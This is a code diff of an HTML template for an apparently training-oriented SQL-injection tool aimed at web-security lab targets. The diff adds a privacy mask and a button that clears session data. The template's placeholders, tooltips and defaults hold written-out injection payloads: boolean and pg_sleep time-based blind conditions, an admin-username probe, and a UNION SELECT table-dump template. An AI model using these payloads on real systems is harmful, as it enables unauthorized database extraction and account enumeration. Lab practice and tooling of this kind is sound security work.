@@ -4,14 +4,20 @@
 
 {% block content %}
 <header class="page-header">
-  <div>
-    <div class="hero-eyebrow">模块二 · 注入利用</div>
-    <h1>Cookie 盲注提取</h1>
-    <p class="muted-text">
-      支持布尔与时间两种判据；注入点当前固定为 <strong>Cookie</strong>（URL 参数与请求头暂不支持）；按二分法逐字符猜解（约 <code>log₂(字符集) × 长度</code> 次请求），结果只保存于当前进程内存、不写入磁盘或历史存档，仅限授权靶场、SRC 范围与自建环境。
-    </p>
-  </div>
+  <div class="hero-eyebrow">模块 02</div>
+  <h1>Cookie 盲注</h1>
+  <p>仅限已授权的靶场和测试环境。网页任务保存在服务内存中，关闭页面不会清除会话记录。</p>
 </header>
+
+<div class="privacy-bar" id="privacy-bar">
+  <label class="checkbox-label">
+    <input type="checkbox" id="privacy-shield" checked autocomplete="off"> 遮挡敏感内容
+  </label>
+  <small>仅影响当前页面显示，同一浏览器会话共享记录。</small>
+  <button type="button" class="btn btn-secondary btn-mini" id="clear-private">清除本会话数据</button>
+  <span role="alert" id="privacy-error"></span>
+</div>
+<div id="private-view" class="shielded">
 
 <section class="panel">
   <div class="tab-bar" role="tablist" aria-label="任务类型">
@@ -32,8 +38,8 @@
       <span class="help-tip" tabindex="0"
         data-tip="干啥的：带注入点的那个页面完整地址。注入发生在 Cookie 里，所以 URL 本身不需要带 payload。&#10;怎么调：直接从浏览器地址栏复制，例如 https://xxx.web-security-academy.net/filter?category=Gifts。">?</span>
     </label>
-    <textarea
-      id="url"
+    <textarea autocomplete="off"
+      id="url" data-private-input spellcheck="false"
       rows="3"
       placeholder="https://xxxx.web-security-academy.net/filter?category=Gifts&#10;URL 本身不用带 payload，注入发生在下面的 Cookie 模板里"
     ></textarea>
@@ -48,8 +54,8 @@
       </label>
       <button class="btn btn-secondary btn-mini" id="insert-payload-btn" type="button">插入 {payload}</button>
     </div>
-    <textarea
-      id="cookie-template"
+    <textarea autocomplete="off"
+      id="cookie-template" data-private-input spellcheck="false"
       rows="2"
       placeholder="TrackingId=abc123{payload}; session=xyz"
     ></textarea>
@@ -64,7 +70,7 @@
           data-tip="干啥的：这一段决定 SQL 长什么样，程序会把 SQL 条件替换到 {condition} 的位置。&#10;怎么调：MySQL 布尔用 ' AND ({condition})--;；PostgreSQL 时间盲注用 '||(SELECT CASE WHEN ({condition}) THEN pg_sleep({sleep}) ELSE pg_sleep(0) END)-- 。&#10;{sleep} 会被替换成下面「sleep 秒数」的值。">?</span>
       </label>
     </div>
-    <textarea
+    <textarea autocomplete="off"
       id="payload-template"
       rows="2"
       placeholder="' AND ({condition})--;"
@@ -210,7 +216,7 @@
           <span class="help-tip help-tip-right" tabindex="0"
             data-tip="干啥的：访问靶场需要走代理时填这里。&#10;怎么调：例如 http://127.0.0.1:17890；留空表示直连，不读系统代理环境变量。">?</span>
         </label>
-        <input id="proxy" type="text" autocomplete="off" placeholder="http://127.0.0.1:17890">
+        <input id="proxy" data-private-input spellcheck="false" type="text" autocomplete="off" placeholder="http://127.0.0.1:17890">
       </div>
     </div>
   </details>
@@ -220,7 +226,7 @@
     <button class="btn btn-danger-outline" id="stop-btn" type="button" disabled>停止</button>
   </div>
 
-  <div class="alert-error hidden" id="error-box"></div>
+  <div class="alert-error hidden" id="error-box" data-private-output></div>
   </div><!-- /task-blind -->
 
   <div id="task-names" class="tab-pane">
@@ -243,7 +249,7 @@
         <span class="help-tip" tabindex="0"
           data-tip="和盲注一样：填带注入点的页面地址，URL 本身不用带 payload。">?</span>
       </label>
-      <input id="n-url" type="text" autocomplete="off" placeholder="https://xxxx.web-security-academy.net/filter?category=Gifts">
+      <input id="n-url" data-private-input spellcheck="false" type="text" autocomplete="off" placeholder="https://xxxx.web-security-academy.net/filter?category=Gifts">
     </div>
 
     <div class="field-group">
@@ -252,7 +258,7 @@
         <span class="help-tip" tabindex="0"
           data-tip="整条 Cookie 粘进来，在要注入的值后面写 {payload}。中文名会自动 URL 编码。">?</span>
       </label>
-      <textarea id="n-cookie-template" rows="2" placeholder="TrackingId=abc123{payload}; session=xyz"></textarea>
+      <textarea autocomplete="off" id="n-cookie-template" data-private-input spellcheck="false" rows="2" placeholder="TrackingId=abc123{payload}; session=xyz"></textarea>
     </div>
 
     <div class="field-group">
@@ -261,7 +267,7 @@
         <span class="help-tip" tabindex="0"
           data-tip="和盲注一样：MySQL 用 ' AND ({condition})--;；PostgreSQL 时间用 '||(SELECT CASE WHEN ({condition}) THEN pg_sleep({sleep}) ELSE pg_sleep(0) END)-- 。">?</span>
       </label>
-      <textarea id="n-payload-template" rows="2">' AND ({condition})--;</textarea>
+      <textarea autocomplete="off" id="n-payload-template" rows="2">' AND ({condition})--;</textarea>
     </div>
 
     <div class="field-group">
@@ -270,7 +276,7 @@
         <span class="help-tip" tabindex="0"
           data-tip="程序把 {name} 换成名单里的每个名字，拼成一条 SQL 条件。&#10;例如 (SELECT COUNT(*) FROM users WHERE username='{name}' AND role='admin')>0；有 is_admin 列就改成 is_admin=1。">?</span>
       </label>
-      <textarea id="n-condition-template" rows="2">(SELECT COUNT(*) FROM users WHERE username='{name}' AND role='admin')>0</textarea>
+      <textarea autocomplete="off" id="n-condition-template" rows="2">(SELECT COUNT(*) FROM users WHERE username='{name}' AND role='admin')>0</textarea>
     </div>
 
     <div class="field-group">
@@ -317,7 +323,7 @@
         <span class="help-tip" tabindex="0"
           data-tip="把员工列表页或 UNION 响应的整段 HTML 贴进来，点「提取名单」会把表格、链接、列表里的文字抓出来，填到下面的名单框。">?</span>
       </label>
-      <textarea id="n-html-paste" rows="5" placeholder="把 F12 里响应包的 HTML 整段贴进来"></textarea>
+      <textarea autocomplete="off" id="n-html-paste" data-private-input spellcheck="false" rows="5" placeholder="把 F12 里响应包的 HTML 整段贴进来"></textarea>
       <div class="form-grid form-grid-2">
         <div class="field-group">
           <label class="label-with-tip" for="n-extract-column">
@@ -339,7 +345,7 @@
         <span class="help-tip" tabindex="0"
           data-tip="从员工表、通讯录或别处拿到的用户名，一行一个。中文名会 URL 编码后再发请求。">?</span>
       </label>
-      <textarea id="n-names-text" rows="8" placeholder="张三&#10;李四&#10;王五"></textarea>
+      <textarea autocomplete="off" id="n-names-text" data-private-input spellcheck="false" rows="8" placeholder="张三&#10;李四&#10;王五"></textarea>
     </div>
 
     <div class="action-buttons">
@@ -347,9 +353,9 @@
       <button class="btn btn-danger-outline" id="n-stop-btn" type="button" disabled>停止</button>
     </div>
 
-    <div class="alert-error hidden" id="n-error-box"></div>
+    <div class="alert-error hidden" id="n-error-box" data-private-output></div>
 
-    <div id="n-progress" class="hidden">
+    <div id="n-progress" data-private-output class="hidden">
       <h3>判定进度</h3>
       <p class="muted-text" id="n-progress-text">—</p>
       <h3>命中结果</h3>
@@ -364,7 +370,7 @@
           <span class="help-tip" tabindex="0"
             data-tip="在 URL 的注入位置写 {payload}，程序会替换成 UNION 语句。&#10;例如 http://target/filter?category=Gifts{payload}">?</span>
         </label>
-        <input id="u-url-template" type="text" autocomplete="off" placeholder="http://target/filter?category=Gifts{payload}">
+        <input id="u-url-template" data-private-input spellcheck="false" type="text" autocomplete="off" placeholder="http://target/filter?category=Gifts{payload}">
       </div>
 
       <div class="form-grid form-grid-2">
@@ -384,16 +390,16 @@
           <span class="help-tip" tabindex="0"
             data-tip="程序把 {fields} 和 {table} 替换进模板，再拼到 URL 的 {payload} 位置。">?</span>
         </label>
-        <textarea id="u-payload-template" rows="2">' UNION SELECT {fields} FROM {table}--</textarea>
+        <textarea autocomplete="off" id="u-payload-template" rows="2">' UNION SELECT {fields} FROM {table}--</textarea>
       </div>
 
       <div class="action-buttons">
         <button class="btn btn-primary" id="u-start-btn" type="button">开始拖库</button>
       </div>
 
-      <div class="alert-error hidden" id="u-error-box"></div>
+      <div class="alert-error hidden" id="u-error-box" data-private-output></div>
 
-      <div id="u-result" class="hidden">
+      <div id="u-result" data-private-output class="hidden">
         <h3>拖出来的数据</h3>
         <div id="u-table-wrap" class="muted-text">—</div>
       </div>
@@ -433,13 +439,15 @@
   <div class="field-group">
     <div class="result-output-head">
       <span class="label-with-tip">已提取内容</span>
-      <button class="btn btn-secondary btn-mini" id="copy-btn" type="button" disabled>复制结果</button>
+      <button class="btn btn-secondary btn-mini" id="copy-btn" data-private-output type="button" disabled>复制结果</button>
     </div>
-    <code class="result-output-code" id="password-box">—</code>
+    <code class="result-output-code" id="password-box" data-private-output>—</code>
   </div>
 </section>
+</div>
 {% endblock %}
 
 {% block scripts %}
+<script src="{{ url_for('static', filename='privacy.js') }}"></script>
 <script src="{{ url_for('static', filename='sqli.js') }}"></script>
 {% endblock %}
